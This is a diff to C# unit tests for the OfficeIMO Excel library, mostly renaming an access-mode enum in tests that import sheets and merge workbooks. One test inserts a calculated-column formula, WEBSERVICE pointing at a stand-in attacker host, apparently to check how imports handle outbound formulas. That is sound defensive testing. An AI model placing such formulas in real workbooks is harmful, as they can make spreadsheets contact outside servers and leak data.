@@ -27,7 +27,7 @@ namespace OfficeIMO.Tests {
             Assert.Equal(ExcelWorksheetCopyMode.Values, new ExcelSheetImportOptions().CopyMode);
             Assert.Equal(ExcelWorksheetCopyMode.Values, new ExcelWorkbookMergeOptions().CopyMode);
 
-            using (var source = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = DocumentAccessMode.ReadOnly }))
+            using (var source = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = OfficeDocumentAccessMode.ReadOnly }))
             using (var target = ExcelDocument.Create(targetPath)) {
                 target.ImportSheet(source.GetSheet("Source"), "Imported");
                 target.Save();
@@ -57,7 +57,7 @@ namespace OfficeIMO.Tests {
 
             AddTableCalculatedColumnFormula(sourcePath, "Source", "Result", "WEBSERVICE(\"https://attacker.invalid/\")");
 
-            using (var source = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = DocumentAccessMode.ReadOnly }))
+            using (var source = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = OfficeDocumentAccessMode.ReadOnly }))
             using (var target = ExcelDocument.Create(targetPath)) {
                 target.ImportSheet(source.GetSheet("Source"), "Imported");
                 target.Save();
@@ -85,7 +85,7 @@ namespace OfficeIMO.Tests {
             }
 
             AddExternalWorkbookReference(sourcePath);
-            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = DocumentAccessMode.ReadOnly });
+            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = OfficeDocumentAccessMode.ReadOnly });
             using var targetDocument = ExcelDocument.Create(targetPath);
 
             InvalidOperationException exception = Assert.Throws<InvalidOperationException>(() =>
@@ -109,7 +109,7 @@ namespace OfficeIMO.Tests {
             AddDefinedName(sourcePath, "NameTwo", "NameThree+1");
             AddDefinedName(sourcePath, "NameThree", "1");
 
-            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = DocumentAccessMode.ReadOnly });
+            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = OfficeDocumentAccessMode.ReadOnly });
             using var targetDocument = ExcelDocument.Create(targetPath);
             int originalSheetCount = targetDocument.Sheets.Count;
             InvalidOperationException exception = Assert.Throws<InvalidOperationException>(() =>
@@ -137,7 +137,7 @@ namespace OfficeIMO.Tests {
             AddDefinedName(sourcePath, "ThirdName", "FourthName+1");
             AddDefinedName(sourcePath, "FourthName", "1");
 
-            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = DocumentAccessMode.ReadOnly });
+            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = OfficeDocumentAccessMode.ReadOnly });
             using var targetDocument = ExcelDocument.Create(targetPath);
             int originalSheetCount = targetDocument.Sheets.Count;
             InvalidOperationException exception = Assert.Throws<InvalidOperationException>(() =>
@@ -163,7 +163,7 @@ namespace OfficeIMO.Tests {
             AddDefinedName(sourcePath, "Rate", "1");
             AddDefinedName(sourcePath, "Rate", "2", localSheetId: 1U);
 
-            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = DocumentAccessMode.ReadOnly });
+            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = OfficeDocumentAccessMode.ReadOnly });
             using var targetDocument = ExcelDocument.Create(targetPath);
             ExcelWorkbookMergeResult result = targetDocument.MergeWorkbookFrom(sourceDocument, new ExcelWorkbookMergeOptions {
                 CopyMode = ExcelWorksheetCopyMode.Package,
@@ -188,7 +188,7 @@ namespace OfficeIMO.Tests {
             AddDefinedName(sourcePath, "Rate", "1");
             AddDefinedName(sourcePath, "Rate", "2", localSheetId: 1U);
 
-            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = DocumentAccessMode.ReadOnly });
+            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = OfficeDocumentAccessMode.ReadOnly });
             using var targetDocument = ExcelDocument.Create(targetPath);
             targetDocument.MergeWorkbookFrom(sourceDocument, new ExcelWorkbookMergeOptions {
                 CopyMode = ExcelWorksheetCopyMode.Package,
@@ -238,7 +238,7 @@ namespace OfficeIMO.Tests {
                 worksheet.Save();
             }
 
-            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = DocumentAccessMode.ReadOnly });
+            using var sourceDocument = ExcelDocument.Load(sourcePath, new ExcelLoadOptions { AccessMode = OfficeDocumentAccessMode.ReadOnly });
             using var targetDocument = ExcelDocument.Create(targetPath);
             ExcelSheet copied = targetDocument.ImportSheet(sourceDocument.GetSheet("Rows"), "Imported", ExcelSheetNameValidationMode.Sanitize, new ExcelSheetImportOptions {
                 CopyMode = ExcelWorksheetCopyMode.Package
